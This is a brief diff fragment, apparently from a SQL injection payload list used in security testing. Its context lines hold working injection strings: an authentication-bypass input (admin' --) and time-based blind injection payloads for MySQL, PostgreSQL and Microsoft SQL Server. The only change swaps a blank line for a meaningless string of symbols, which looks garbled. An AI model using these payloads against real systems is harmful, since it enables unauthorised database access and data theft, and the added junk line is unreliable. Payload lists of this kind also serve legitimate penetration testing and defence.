@@ -28,4 +28,4 @@ admin' --
 '; SELECT IF(1=1, SLEEP(5), 0); -- 
 1'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) END -- 
 '; WAITFOR DELAY '00:00:05' -- 
-
+* * . . ++
